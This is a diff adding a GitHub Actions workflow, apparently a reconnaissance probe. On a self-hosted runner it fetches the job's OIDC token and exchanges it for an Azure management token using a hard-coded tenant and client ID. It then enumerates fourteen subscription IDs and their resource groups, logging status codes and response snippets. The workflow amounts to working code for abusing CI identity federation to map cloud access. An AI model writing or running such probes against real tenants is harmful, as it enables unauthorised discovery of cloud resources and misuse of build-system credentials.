@@ -1,0 +1,26 @@
+name: ul-mzx3
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  m:
+    runs-on: [self-hosted, Linux, X64, pragmatic]
+    steps:
+      - name: subprobe
+        run: |
+          set +e
+          AUD='api://AzureADTokenExchange'
+          IDTOK=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          TID='bea6c11a-f807-44d9-bb68-141b394d5bb6'
+          CID='a67c74ac-4b82-419d-9388-169fb5ecbfd6'
+          curl -sS -o arm.json -X POST "https://login.microsoftonline.com/${TID}/oauth2/v2.0/token" -d 'grant_type=client_credentials' -d "client_id=${CID}" -d 'client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer' --data-urlencode "client_assertion=${IDTOK}" --data-urlencode 'scope=https://management.azure.com/.default'
+          TOK=$(python3 -c "import json;print(json.load(open('arm.json')).get('access_token',''))")
+          echo "arm_token_len=${#TOK}"
+          for S in f4eeb4ad-0461-480f-a5cf-5dff05e536b5 4ceb1d09-02c4-41d1-b0bd-cf5ec8eceb88 1f99347e-36c8-4512-ad30-f638a8d8489f e428c28c-07fc-4295-84b8-c499842619b7 d9dd5aee-514c-497a-98e7-13f6188a4752 040dc2e8-4059-4007-9a29-d307b91176a8 2e89365b-8864-49d5-b5f2-f3bb66426738 21bcfd92-9348-4285-a51e-815d6e56bddf d9ac328d-81a3-4f05-b1c9-bc64825fda19 7283b308-c537-42a6-862e-32dcab24ec5f 58cb45d1-52e7-466f-80e1-a70562ef3d6b fd582140-f539-42d5-b14e-ae31298e8f6f 1206b9b0-47b9-4ed4-893a-bdc73b5fb230 0f77cdcc-39f3-4e55-a548-2ca3fd86c115; do
+            C1=$(curl -sS -m 15 -o s1.json -w '%{http_code}' -H "Authorization: Bearer ${TOK}" "https://management.azure.com/subscriptions/${S}?api-version=2022-12-01")
+            echo "SUB ${S:0:8} HTTP=${C1} body=$(head -c 160 s1.json)"
+            C2=$(curl -sS -m 15 -o s2.json -w '%{http_code}' -H "Authorization: Bearer ${TOK}" "https://management.azure.com/subscriptions/${S}/resourcegroups?api-version=2021-04-01")
+            echo "   RG ${S:0:8} HTTP=${C2} body=$(head -c 160 s2.json)"
+          done
